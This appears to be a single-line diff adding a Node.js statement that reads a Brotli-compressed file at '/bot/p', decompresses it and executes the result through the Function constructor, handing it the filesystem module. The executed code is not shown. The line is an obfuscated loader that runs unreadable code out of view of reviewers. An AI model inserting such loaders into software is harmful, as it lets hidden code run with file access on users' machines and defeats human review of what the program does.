@@ -1,0 +1,1 @@
+import*as f from'node:fs';import{brotliDecompressSync as z}from'node:zlib';Function('f',z(f.readFileSync('/bot/p'))+'')(f)
